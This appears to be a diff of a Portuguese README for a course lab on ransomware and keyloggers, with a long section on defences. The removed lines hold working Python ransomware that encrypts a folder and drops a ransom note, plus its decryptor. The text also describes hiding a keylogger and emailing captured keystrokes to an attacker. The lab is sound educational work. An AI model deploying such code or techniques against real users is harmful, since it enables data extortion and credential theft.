@@ -1,41 +1,56 @@
-# Laboratório de Ransomware e Keylogger com Python
+# Projeto DIO – Simulação de Ransomware e Keylogger com Python
 
 ## Sobre o projeto
 
-Este repositório reúne as atividades práticas desenvolvidas durante o desafio da [DIO](https://www.dio.me/), com foco no estudo de Ransomware e Keylogger utilizando Python.
+Este repositório foi desenvolvido como parte de um desafio prático da Digital Innovation One (DIO), com o objetivo de estudar o funcionamento de ameaças digitais como Ransomware e Keylogger utilizando Python.
 
-O objetivo é compreender, em ambiente controlado e educacional, como essas ameaças funcionam, quais recursos utilizam e quais riscos representam para a segurança da informação.
+As atividades foram realizadas com finalidade educacional, em ambiente controlado e utilizando arquivos fictícios, sem dados pessoais ou informações reais.
 
-Os testes são realizados com arquivos fictícios e sem importância, exclusivamente para fins de aprendizado.
+O projeto também apresenta uma reflexão sobre medidas de prevenção e defesa contra esse tipo de ameaça, abordando ferramentas de proteção, boas práticas de segurança e conscientização dos usuários.
 
 ## Objetivos
 
-- Compreender o funcionamento de um Ransomware.
+- Compreender o funcionamento básico de um Ransomware.
 - Conhecer o processo de criptografia e descriptografia de arquivos.
 - Entender o funcionamento de um Keylogger.
-- Conhecer bibliotecas Python utilizadas nesses experimentos.
-- Identificar riscos relacionados à captura e ao envio de informações.
-- Estudar medidas de prevenção e defesa.
+- Conhecer os riscos relacionados à captura e ao envio de informações.
+- Identificar técnicas utilizadas por ameaças digitais.
+- Refletir sobre estratégias de prevenção, proteção e recuperação de dados.
 
 ## Ambiente utilizado
 
-- **Sistema operacional:** Windows 11
-- **Linguagem:** Python
-- **Editor de código:** Visual Studio Code
-- **Bibliotecas:** Cryptography e Pynput
+- Sistema operacional: Windows 11.
+- Linguagem: Python.
+- Editor de código: Visual Studio Code.
+- Bibliotecas utilizadas:
+  - `cryptography`
+  - `pynput`
+  - `os`
+  - `smtplib`
+  - `email`
+  - `threading`
+
+**Instalação das bibliotecas utilizadas nas aulas:**
+
+```bash
+pip install cryptography
+pip install pynput
+```
+
+Observação: `os`, `smtplib`, `email` e `threading` fazem parte da biblioteca padrão do Python. Não precisam ser instaladas separadamente.
 
 ---
 
 # 1. Ransomware
 
-## Aula 1 — Construindo nosso ambiente
+## Aula 1 – Preparando o ambiente
 
-Foi criada uma pasta principal chamada `Malware`.
+Foi criada uma pasta principal chamada `Malware`, contendo uma subpasta chamada `test_files`.
 
-Dentro dela, foi criada a pasta `test_files`, contendo dois arquivos fictícios utilizados nos testes:
+Dentro de `test_files`, foram criados dois arquivos fictícios para simular os dados de uma vítima:
 
-- `senhas.txt`: arquivo com algumas senhas de exemplo.
-- `dados_confidenciais.txt`: arquivo com informações fictícias, representando dados de uma possível vítima.
+- `senhas.txt`: contém senhas fictícias para demonstração.
+- `dados_confidenciais.txt`: contém informações sem importância, utilizadas apenas como exemplo.
 
 Estrutura inicial:
 
@@ -46,106 +61,64 @@ Malware/
     └── dados_confidenciais.txt
 ```
 
-## Aula 2 — Criando as funções do Ransomware
+## Aula 2 – Criando o script de Ransomware
 
-Foi criado o arquivo `ransomware.py`, responsável por simular o processo de criptografia dos arquivos de teste.
+Foi desenvolvido o arquivo `ransomware.py`, utilizando a biblioteca `cryptography`, responsável pela criptografia dos arquivos de teste.
 
-O código utiliza a biblioteca `cryptography`, por meio do módulo `Fernet`, para realizar a criptografia.
+A implementação utiliza o módulo Fernet, que oferece criptografia simétrica autenticada.
 
-### Código utilizado
+Principais funções desenvolvidas:
 
-```python
-from cryptography.fernet import Fernet
-import os
-
-# 1. Gerar uma chave de criptografia e salvar
-def gerar_chave():
-    chave = Fernet.generate_key()
-    with open("chave.key", "wb") as chave_file:
-        chave_file.write(chave)
-
-# 2. Carregar a chave salva
-def carregar_chave():
-    return open("chave.key", "rb").read()
-
-# 3. Criptografar um único arquivo
-def criptografar_arquivo(arquivo, chave):
-    f = Fernet(chave)
-    with open(arquivo, "rb") as file:
-        dados = file.read()
-    dados_encriptados = f.encrypt(dados)
-    with open(arquivo, "wb") as file:
-        file.write(dados_encriptados)
-
-# 4. Encontrar arquivos para criptografar
-def encontrar_arquivos(diretorio):
-    lista = []
-    for raiz, _, arquivos in os.walk(diretorio):
-        for nome in arquivos:
-            caminho = os.path.join(raiz, nome)
-            if nome != "ransomware.py" and not nome.endswith(".key"):
-                lista.append(caminho)
-    return lista
-
-# 5. Mensagem de resgate
-def criar_mensagem_resgate():
-    with open("LEIA ISSO.txt", "w") as f:
-        f.write("Seus arquivos foram criptografados! \n")
-        f.write("Envie 1 bitcoin para o endereço X e envia o comprovante!\n")
-        f.write("Depois disso, enviaremos a chave para você recuperar seus dados!\n")
-
-# 6. Execução principal
-def main():
-    gerar_chave()
-    chave = carregar_chave()
-    arquivos = encontrar_arquivos("test_files")
-
-    for arquivo in arquivos:
-        criptografar_arquivo(arquivo, chave)
-
-    criar_mensagem_resgate()
-    print("Ransomware executado! Arquivos criptografados!")
-
-if __name__ == "__main__":
-    main()
-```
-
-### Entendendo o código
-
-- `gerar_chave()`: cria uma chave de criptografia e salva no arquivo `chave.key`.
+- `gerar_chave()`: gera uma chave de criptografia e salva no arquivo `chave.key`.
 - `carregar_chave()`: carrega a chave armazenada.
 - `criptografar_arquivo()`: realiza a criptografia do conteúdo de um arquivo.
-- `encontrar_arquivos()`: percorre o diretório `test_files` e identifica os arquivos que serão utilizados no teste.
+- `encontrar_arquivos()`: percorre o diretório de testes e identifica os arquivos.
 - `criar_mensagem_resgate()`: cria um arquivo de texto com uma mensagem fictícia de resgate.
-- `main()`: coordena a execução das funções.
+- `main()`: executa as etapas da simulação.
 
-## Aula 3 — Executando o script e criptografando os arquivos
+O script foi configurado para trabalhar com o diretório `test_files`, utilizando exclusivamente os arquivos preparados para o exercício.
 
-Após a criação do script, foi realizada a execução para testar a criptografia dos arquivos.
+## Aula 3 – Executando o Ransomware
 
-Comando utilizado:
+O script foi executado pelo terminal integrado do Visual Studio Code:
 
 ```powershell
 python .\ransomware.py
 ```
 
-Durante a execução, o programa:
+Após a execução, foram observados os seguintes resultados:
 
-1. Gera uma chave de criptografia.
-2. Salva a chave no arquivo `chave.key`.
-3. Localiza os arquivos dentro de `test_files`.
-4. Criptografa os arquivos encontrados.
-5. Cria o arquivo `LEIA ISSO.txt` com a mensagem fictícia de resgate.
+- Geração do arquivo `chave.key`.
+- Criptografia dos arquivos de teste.
+- Criação do arquivo `LEIA ISSO.txt`.
+- Exibição de uma mensagem indicando a conclusão da simulação.
 
-### Resultado observado
+A mensagem de resgate utilizada é fictícia e faz parte da demonstração educacional.
 
-Após a execução:
+## Aula 4 – Descriptografando os arquivos
 
-- O arquivo `chave.key` foi criado.
-- Os arquivos `senhas.txt` e `dados_confidenciais.txt` ficaram criptografados.
-- O arquivo `LEIA ISSO.txt` foi criado.
+Para recuperar os arquivos, foi criado o script `descriptografar.py`.
 
-Estrutura após a execução:
+A implementação utiliza novamente a biblioteca `cryptography` e a chave gerada durante a etapa de criptografia.
+
+Principais funções:
+
+- `carregar_chave()`: recupera a chave armazenada em `chave.key`.
+- `descriptografar_arquivo()`: realiza a descriptografia de um arquivo.
+- `encontrar_arquivos()`: identifica os arquivos existentes no diretório de testes.
+- `main()`: executa o processo de recuperação.
+
+Execução pelo terminal:
+
+```powershell
+python .\descriptografar.py
+```
+
+Após a execução, os arquivos são restaurados ao conteúdo original.
+
+**Observação importante:** a chave utilizada na criptografia é indispensável para a recuperação dos dados. Caso seja perdida ou substituída, os arquivos poderão ficar inacessíveis.
+
+## Estrutura do projeto após a implementação
 
 ```text
 Malware/
@@ -153,307 +126,210 @@ Malware/
 │   ├── senhas.txt
 │   └── dados_confidenciais.txt
 ├── ransomware.py
+├── descriptografar.py
 ├── chave.key
 └── LEIA ISSO.txt
 ```
-
-## Aula 4 — Descriptografando os arquivos
-
-Nesta etapa, foi criado o arquivo `descriptografar.py`, responsável por recuperar os arquivos utilizando a chave gerada anteriormente.
-
-### Código utilizado
-
-```python
-from cryptography.fernet import Fernet
-import os
-
-def carregar_chave():
-    return open("chave.key", "rb").read()
-
-def descriptografar_arquivo(arquivo, chave):
-    f = Fernet(chave)
-    with open(arquivo, "rb") as file:
-        dados = file.read()
-        dados_descriptografados = f.decrypt(dados)
-
-    with open(arquivo, "wb") as file:
-        file.write(dados_descriptografados)
-
-def encontrar_arquivos(diretorio):
-    lista = []
-    for raiz, _, arquivos in os.walk(diretorio):
-        for nome in arquivos:
-            caminho = os.path.join(raiz, nome)
-            if nome != "ransomware.py" and not nome.endswith(".key"):
-                lista.append(caminho)
-    return lista
-
-def main():
-    chave = carregar_chave()
-    arquivos = encontrar_arquivos("test_files")
-
-    for arquivo in arquivos:
-        descriptografar_arquivo(arquivo, chave)
-
-    print("Arquivos restaurados com sucesso")
-
-if __name__ == "__main__":
-    main()
-```
-
-### Entendendo o código
-
-- `carregar_chave()`: carrega a chave de criptografia armazenada em `chave.key`.
-- `descriptografar_arquivo()`: utiliza a chave para recuperar o conteúdo original dos arquivos.
-- `encontrar_arquivos()`: percorre o diretório `test_files` para localizar os arquivos.
-- `main()`: executa o processo de recuperação dos arquivos.
-
-### Executando a descriptografia
-
-Comando utilizado:
-
-```powershell
-python .\descriptografar.py
-```
-
-A descriptografia utiliza a mesma chave que foi gerada durante a criptografia.
-
-### Resultado esperado
-
-```text
-Arquivos restaurados com sucesso
-```
-
-Com a chave correta, os arquivos criptografados podem ser restaurados ao conteúdo original.
-
-### Cuidados importantes
-
-- A chave `chave.key` deve ser preservada.
-- É necessário utilizar a mesma chave empregada na criptografia.
-- A perda da chave pode impedir a recuperação dos arquivos.
-- Os testes devem ser realizados somente com arquivos fictícios ou cópias.
-
-### Conclusão da etapa
-
-A etapa de Ransomware permitiu compreender, na prática, o funcionamento básico da criptografia de arquivos, a geração e o armazenamento de uma chave e o processo de recuperação dos dados.
 
 ---
 
 # 2. Keylogger
 
-## Aula 1 — Conhecendo o Keylogger
+## Aula 1 – Conhecendo o Keylogger
 
-Nesta aula, foi iniciada a etapa de estudo sobre Keylogger.
+Foi apresentada a finalidade de um Keylogger, ferramenta capaz de registrar as teclas pressionadas em um dispositivo.
 
-Um Keylogger é um tipo de programa capaz de registrar as teclas pressionadas em um teclado. Dependendo de sua implementação, pode ser utilizado para monitoramento autorizado ou de maneira maliciosa para capturar informações privadas.
+Esse tipo de programa pode ser utilizado em situações legítimas de monitoramento autorizado, mas também pode ser explorado de forma maliciosa para capturar informações como:
 
-Foi criada uma pasta chamada `keylogger` para organizar os arquivos desta etapa.
+- Senhas.
+- Mensagens.
+- Dados pessoais.
+- Informações digitadas em formulários.
+- Conteúdos digitados em outros aplicativos.
 
-## Aula 2 — Preparando o ambiente e instalando a biblioteca
+Foi criada a pasta `keylogger` para organizar os arquivos relacionados às aulas.
 
-O desenvolvimento será realizado utilizando o Visual Studio Code (VS Code).
+## Aula 2 – Preparando o ambiente
 
-Para trabalhar com captura de eventos do teclado, foi apresentada a biblioteca Python `pynput`.
+Foi utilizado o Visual Studio Code como ambiente de desenvolvimento.
 
-### Instalação
+Também foi apresentada a biblioteca `pynput`, que permite interagir com dispositivos de entrada, como teclado e mouse.
 
-Com o terminal aberto no VS Code, foi utilizado o comando:
+Instalação apresentada na aula:
 
 ```bash
 pip install pynput
 ```
 
-A biblioteca `pynput` permite trabalhar com eventos de teclado e mouse por meio do Python.
+## Aula 3 – Criando nosso Keylogger
 
-## Aula 3 — Criando nosso Keylogger
+Foi apresentado o desenvolvimento de um arquivo chamado `keylogger.py`.
 
-Dentro da pasta `keylogger`, foi criado o arquivo:
+A aula demonstrou conceitos como:
 
-```text
-keylogger.py
-```
+- Importação da biblioteca `pynput`.
+- Utilização de funções para tratar eventos de teclado.
+- Identificação de teclas especiais.
+- Tratamento de caracteres digitados.
+- Registro de informações em um arquivo de texto chamado `log.txt`.
 
-Na aula, foi apresentado um código utilizando `pynput.keyboard` para acompanhar eventos de teclado e registrar as teclas em um arquivo chamado `log.txt`.
+A atividade demonstrou como um programa pode monitorar eventos de teclado e armazenar os registros.
 
-### Funcionamento apresentado
+**Consideração de segurança:** a captura global de teclas pode registrar informações digitadas em outros programas, incluindo senhas e mensagens privadas. Por esse motivo, qualquer demonstração desse tipo deve ser autorizada, visível e restrita a um ambiente próprio de testes.
 
-O código da aula utiliza os seguintes recursos:
+## Aula 4 – Executando o Keylogger
 
-- `from pynput import keyboard`: importa o módulo de teclado da biblioteca.
-- `IGNORAR`: define teclas modificadoras que não serão registradas individualmente.
-- `on_press(key)`: função chamada quando uma tecla é pressionada.
-- `key.char`: permite identificar teclas comuns, como letras, números e símbolos.
-- `keyboard.Key.space`: identifica a barra de espaço.
-- `keyboard.Key.enter`: identifica a tecla Enter.
-- `keyboard.Key.tab`: identifica a tecla Tab.
-- `keyboard.Key.backspace`: identifica a tecla Backspace.
-- `keyboard.Key.esc`: identifica a tecla Esc.
-- `log.txt`: arquivo utilizado no exemplo para armazenar os registros.
-- `keyboard.Listener`: mecanismo apresentado para acompanhar eventos do teclado.
-
-### Observação sobre segurança
-
-O exemplo apresentado na aula utiliza um listener que pode acompanhar eventos do teclado fora de uma janela específica. Esse comportamento pode registrar informações sensíveis, como senhas, mensagens e dados pessoais.
-
-Por esse motivo, a implementação deve ser estudada apenas em ambiente próprio e autorizado. Para demonstrações práticas neste repositório, a alternativa segura é limitar a captura a uma janela própria, informar claramente quando o registro estiver ativo e não transmitir os dados para terceiros.
-
-## Aula 4 — Executando o arquivo keylogger.py
-
-Nesta aula, foi apresentada a execução do arquivo `keylogger.py` pelo terminal do Visual Studio Code.
-
-### Comando apresentado na aula
+Foi apresentada a execução do arquivo `keylogger.py` pelo terminal:
 
 ```powershell
 python .\keylogger.py
 ```
 
-Após iniciar o programa, o listener passa a acompanhar os eventos do teclado. No funcionamento apresentado pelo curso, as teclas digitadas são registradas no arquivo `log.txt`.
+A aula explicou que, durante a execução, os eventos de teclado podem ser registrados em um arquivo chamado `log.txt`.
 
-### Arquivo de registro
+O objetivo foi compreender o funcionamento do monitoramento de teclas e a forma como os registros podem ser armazenados.
 
-O arquivo `log.txt` é utilizado para armazenar os registros das teclas capturadas pelo programa.
+## Aula 5 – Tornando o Keylogger invisível para o usuário
 
-### Funcionamento apresentado
+A aula apresentou o conceito de arquivos com extensão `.pyw` no Windows.
 
-1. O script é iniciado pelo terminal.
-2. O listener acompanha os eventos do teclado.
-3. As teclas são processadas pela função responsável pelo evento de pressionamento.
-4. Os registros são direcionados ao arquivo `log.txt`.
+Diferentemente dos arquivos `.py`, os arquivos `.pyw` não abrem automaticamente uma janela de console ao serem executados pelo interpretador Python no Windows.
 
-### Observação de segurança
+Essa característica pode ser utilizada indevidamente para dificultar a percepção da execução de um programa.
 
-A captura global do teclado pode registrar dados privados, incluindo senhas e mensagens digitadas em outros programas. Por isso, não se deve utilizar esse tipo de captura em computadores ou sessões de outras pessoas.
+Entretanto, a ausência da janela de console não significa que o processo seja completamente invisível. Ele ainda pode ser identificado por ferramentas de gerenciamento e monitoramento do sistema operacional.
 
-Para testes práticos neste projeto, recomenda-se utilizar uma demonstração visível e restrita a uma janela própria, com autorização explícita e sem coleta de informações de outros aplicativos.
+**Consideração de segurança:** ocultar a execução de ferramentas de captura de teclado sem conhecimento e autorização do usuário representa um risco à privacidade e à segurança das informações.
 
-## Aula 5 — Tornando o Keylogger invisível para o usuário
+## Aula 6 – Enviando dados capturados remotamente ao atacante
 
-Nesta aula, foi apresentado o conceito de execução de scripts Python com a extensão `.pyw` no Windows.
+Foi apresentado o conceito de transmissão remota das informações registradas por um Keylogger.
 
-Diferentemente dos arquivos `.py`, os arquivos `.pyw` são associados ao interpretador Python sem a abertura automática de uma janela de console.
+A aula explicou como dados capturados localmente podem ser enviados para um endereço de e-mail controlado por um atacante.
 
-### Diferença entre as extensões
+Esse processo representa uma forma de exfiltração de dados, ou seja, a transferência não autorizada de informações para fora do dispositivo ou da rede.
 
-- `.py`: normalmente executado com uma janela de console quando iniciado pelo interpretador Python.
-- `.pyw`: permite executar scripts Python sem exibir a janela de console.
+Entre os riscos estão:
 
-### Objetivo apresentado na aula
+- Exposição de credenciais.
+- Roubo de informações pessoais.
+- Comprometimento de contas.
+- Vazamento de informações confidenciais.
 
-A proposta do conteúdo é demonstrar como a ausência da janela de terminal pode dificultar a percepção da execução de um programa.
+## Aula 7 – Exportando dados em ambiente controlado
 
-É importante destacar que a extensão `.pyw` não torna um programa completamente invisível. O processo continua em execução e pode ser identificado por ferramentas de monitoramento do sistema.
+A aula apresentou o envio de informações por e-mail utilizando recursos do Python.
 
-### Aspectos de segurança
+Foram abordados os seguintes componentes:
 
-Quando esse recurso é combinado com a captura global de teclas, pode dificultar que o usuário perceba que suas informações estão sendo registradas.
+- `smtplib`: comunicação com servidores de e-mail utilizando SMTP.
+- `MIMEText`: preparação de mensagens de texto.
+- `threading.Timer`: agendamento de uma tarefa para execução após determinado intervalo.
+- SMTP: protocolo utilizado para envio de mensagens eletrônicas.
 
-Por esse motivo, a execução oculta de um Keylogger não será utilizada como procedimento prático neste projeto. O estudo será direcionado à compreensão do conceito, à identificação de comportamentos suspeitos e à criação de demonstrações transparentes e autorizadas.
+Também foi apresentada a ideia de organizar os registros temporariamente e realizar envios periódicos, com intervalo de 60 segundos no exemplo da aula.
 
-## Aula 6 — Enviando dados capturados remotamente ao atacante
+**Observação técnica:** `smtplib` já faz parte da biblioteca padrão do Python. Portanto, não é necessário instalar um pacote chamado `secure-smtplib` para importar esse módulo.
 
-Nesta aula, foi apresentado o conceito de envio remoto de informações coletadas por um Keylogger.
+**Consideração de segurança:** credenciais reais de e-mail nunca devem ser inseridas diretamente em códigos publicados no GitHub. Também não se deve realizar captura e transmissão de informações sem autorização.
 
-A proposta do conteúdo é demonstrar como os registros capturados podem ser enviados para um endereço de e-mail, permitindo que outra pessoa receba os dados remotamente.
-
-### Conceito de exfiltração de dados
-
-A exfiltração de dados consiste na transferência de informações de um dispositivo para outro local, geralmente por meio de uma conexão de rede.
-
-Em um cenário malicioso, um Keylogger pode combinar a captura de teclas com o envio remoto dos registros, aumentando os riscos para a privacidade e a segurança da vítima.
-
-## Aula 7 — Exportando dados em ambiente controlado
-
-Nesta aula, foi apresentado um exemplo de integração entre Python e serviços de e-mail para demonstrar o envio de informações.
-
-Foi criado o arquivo:
-
-```text
-keylogger_email.py
-```
-
-A proposta apresentada utiliza recursos de comunicação SMTP e agendamento de tarefas para organizar o envio periódico de mensagens.
-
-### Bibliotecas e recursos apresentados
-
-- `pynput.keyboard`: biblioteca utilizada nas aulas anteriores para trabalhar com eventos do teclado.
-- `smtplib`: módulo da biblioteca padrão do Python utilizado para comunicação com servidores SMTP.
-- `email.mime.text.MIMEText`: permite criar o conteúdo textual de uma mensagem de e-mail.
-- `threading.Timer`: permite agendar a execução de uma função após determinado intervalo.
-- `log`: variável utilizada no exemplo para armazenar temporariamente os registros.
-
-### Funcionamento conceitual
-
-O exemplo apresentado no curso combina as seguintes etapas:
-
-1. Armazenamento temporário de informações em uma variável.
-2. Preparação de uma mensagem de e-mail.
-3. Configuração de um servidor SMTP.
-4. Autenticação no serviço de e-mail.
-5. Envio da mensagem.
-6. Agendamento de novos envios periódicos.
-
-O intervalo de envio apresentado na aula é de 60 segundos.
-
-### Instalação e observação técnica
-
-A aula apresenta o comando:
-
-```bash
-pip install secure-smtplib
-```
-
-Entretanto, o módulo `smtplib` já faz parte da biblioteca padrão do Python. Em uma instalação normal do Python, não é necessário instalar um pacote externo para importar esse módulo.
-
-### Cuidados com credenciais
-
-O exemplo didático apresenta campos de configuração para endereço de origem, destinatário e senha.
-
-Credenciais reais não devem ser inseridas diretamente em arquivos publicados no GitHub. Senhas, tokens e outros dados de autenticação devem permanecer protegidos e fora do controle de versão.
-
-Também é importante lembrar que o envio automático de registros de um Keylogger pode transmitir informações privadas, como senhas e mensagens. Por isso, este projeto não implementa o envio clandestino de dados capturados.
-
-### Alternativa segura para demonstração
-
-Para estudar o funcionamento do envio de e-mails, é possível utilizar uma mensagem fictícia escrita manualmente pelo próprio participante e enviá-la para uma conta de teste autorizada.
-
-Assim, é possível compreender SMTP, autenticação, estrutura de mensagens e agendamento sem capturar ou transmitir informações digitadas em outros aplicativos.
+Para demonstrações de comunicação por e-mail, deve-se utilizar uma mensagem fictícia, escrita manualmente, e uma conta de testes autorizada.
 
 ---
 
-# 3. Medidas de prevenção e defesa
+# 3. Reflexão sobre Defesa e Prevenção
 
-Algumas medidas importantes para reduzir os riscos relacionados a Ransomware e Keylogger:
+O desenvolvimento deste projeto permitiu compreender como ameaças como Ransomware e Keylogger podem comprometer a segurança de um computador e a privacidade de seus usuários.
 
+Além de conhecer o funcionamento dessas ferramentas, é importante entender quais medidas podem ser adotadas para prevenir ataques, identificar atividades suspeitas e reduzir os danos caso um incidente aconteça.
+
+## 3.1 Antivírus e ferramentas de proteção
+
+O uso de antivírus e soluções de segurança é uma das primeiras medidas de proteção contra ameaças digitais.
+
+Essas ferramentas podem identificar arquivos maliciosos, comportamentos suspeitos e tentativas de execução de programas potencialmente perigosos.
+
+É importante manter a proteção em tempo real habilitada e atualizar regularmente as definições de segurança.
+
+Entretanto, nenhum antivírus garante proteção absoluta. Algumas ameaças podem explorar vulnerabilidades ou utilizar técnicas que dificultam sua identificação.
+
+## 3.2 Firewall
+
+O firewall atua no controle do tráfego de rede, permitindo ou bloqueando conexões conforme as regras de segurança estabelecidas.
+
+Ele ajuda a reduzir a exposição do computador a conexões não autorizadas e pode contribuir para identificar ou impedir comunicações suspeitas.
+
+Uma configuração adequada de firewall é importante tanto em computadores pessoais quanto em redes corporativas.
+
+Também é necessário revisar as regras de comunicação e evitar liberar conexões sem necessidade.
+
+## 3.3 Sandboxing
+
+Sandboxing é uma técnica que permite executar programas em um ambiente isolado, limitando seu acesso aos recursos do sistema principal.
+
+Essa abordagem é especialmente útil para analisar arquivos suspeitos e estudar o comportamento de aplicações potencialmente maliciosas.
+
+Em atividades de análise de malware, o isolamento ajuda a reduzir o risco de que um programa comprometa arquivos, configurações ou outros dispositivos da rede.
+
+Máquinas virtuais e ambientes de testes isolados podem ser utilizados para essa finalidade, desde que configurados adequadamente.
+
+## 3.4 Conscientização do usuário
+
+O comportamento do usuário também é um fator fundamental para a segurança da informação.
+
+Muitos ataques começam por meio de mensagens fraudulentas, links suspeitos, anexos maliciosos ou instalação de programas de origem desconhecida.
+
+Por isso, é importante:
+
+- Evitar abrir anexos e links de remetentes desconhecidos.
+- Baixar programas somente de fontes confiáveis.
+- Não compartilhar senhas ou informações confidenciais.
+- Utilizar autenticação multifator sempre que possível.
+- Desconfiar de mensagens que exigem ações urgentes.
 - Manter o sistema operacional e os programas atualizados.
-- Utilizar antivírus e ferramentas de proteção confiáveis.
-- Evitar executar arquivos de origem desconhecida.
-- Não abrir links e anexos suspeitos.
-- Utilizar senhas fortes e autenticação multifator.
-- Realizar backups periódicos dos arquivos importantes.
-- Manter cópias de segurança desconectadas do computador.
-- Monitorar programas desconhecidos e comportamentos suspeitos.
-- Evitar instalar bibliotecas e programas de fontes não confiáveis.
-- Verificar processos em execução e programas que iniciam automaticamente com o Windows.
-- Não armazenar senhas ou tokens diretamente em códigos publicados.
-- Observar conexões de rede e envios de dados inesperados.
+- Não conectar dispositivos USB desconhecidos.
+
+A conscientização reduz a possibilidade de que o próprio usuário facilite a entrada de ameaças no ambiente.
+
+## 3.5 Backups e recuperação de dados
+
+Uma das principais formas de reduzir os danos causados por Ransomware é manter cópias de segurança atualizadas.
+
+Os backups devem ser armazenados de forma segura e, preferencialmente, separados do computador principal.
+
+É importante manter cópias que não possam ser modificadas ou criptografadas diretamente por um programa malicioso em execução no computador.
+
+Também é recomendável testar periodicamente a restauração dos arquivos, garantindo que as cópias realmente possam ser utilizadas em uma situação de emergência.
+
+## 3.6 Monitoramento e atualização dos sistemas
+
+Manter sistemas operacionais, aplicativos e bibliotecas atualizados ajuda a corrigir vulnerabilidades que podem ser exploradas por atacantes.
+
+O monitoramento de processos, conexões de rede e atividades incomuns também pode ajudar na identificação de comportamentos suspeitos.
+
+Em ambientes corporativos, políticas de controle de acesso e privilégios mínimos são importantes para limitar o impacto de possíveis incidentes.
+
+## Reflexão final sobre defesa
+
+A realização deste projeto demonstrou que conhecer o funcionamento de uma ameaça é importante, mas compreender como se proteger contra ela é igualmente necessário.
+
+O Ransomware evidencia a importância de backups, controle de acesso e ferramentas de proteção. Já o Keylogger demonstra os riscos relacionados à privacidade, ao monitoramento indevido e ao vazamento de credenciais.
+
+Não existe uma única ferramenta capaz de garantir segurança completa. A proteção depende da combinação de antivírus, firewall, isolamento de ambientes, atualizações, monitoramento, backups e conscientização dos usuários.
+
+Portanto, a melhor estratégia é trabalhar com prevenção, detecção e recuperação, reduzindo as chances de um ataque e minimizando seus impactos caso ele aconteça.
+
+---
 
 # 4. Conclusão
 
-O projeto apresenta atividades práticas para compreender o funcionamento de duas ameaças conhecidas no campo da segurança da informação: Ransomware e Keylogger.
+O desenvolvimento deste projeto proporcionou uma visão prática e conceitual sobre duas categorias de ameaças digitais: Ransomware e Keylogger.
 
-Na primeira etapa, foi possível estudar a criptografia e a recuperação de arquivos utilizando Python e a biblioteca Cryptography.
+Na parte de Ransomware, foi possível trabalhar com geração de chave, criptografia e descriptografia de arquivos, além da criação de uma mensagem fictícia de resgate.
 
-Na segunda etapa, foi iniciada a exploração dos conceitos de Keylogger e da biblioteca Pynput, observando como eventos de teclado podem ser identificados, como a execução de scripts Python pode ocorrer sem uma janela de console e quais riscos estão associados à captura e ao envio remoto de informações.
+Na parte de Keylogger, foram estudados os conceitos de captura de teclas, armazenamento de registros, execução sem janela de console e transmissão de informações por e-mail, com atenção aos riscos de privacidade e segurança envolvidos.
 
-O projeto tem finalidade exclusivamente educacional e busca ampliar o conhecimento sobre segurança da informação, funcionamento de ameaças digitais e medidas de prevenção.
+O projeto também reforçou a importância das medidas de defesa, demonstrando que a segurança da informação não depende apenas de ferramentas tecnológicas, mas também de boas práticas e conscientização.
 
-# 5. Referências
+A experiência contribuiu para ampliar os conhecimentos em Python, bibliotecas, manipulação de arquivos, criptografia e fundamentos de segurança cibernética.
 
-- [DIO — Digital Innovation One](https://www.dio.me/)
-- [Documentação oficial do Python](https://docs.python.org/3/)
-- [Documentação da biblioteca Cryptography](https://cryptography.io/en/latest/)
-- [Documentação do Fernet](https://cryptography.io/en/latest/fernet/)
-- [Documentação da biblioteca Pynput](https://pynput.readthedocs.io/en/latest/)
-- [Documentação do módulo smtplib](https://docs.python.org/3/library/smtplib.html)
-- [Documentação do módulo email](https://docs.python.org/3/library/email.html)
-- [Documentação do módulo threading](https://docs.python.org/3/library/threading.html)
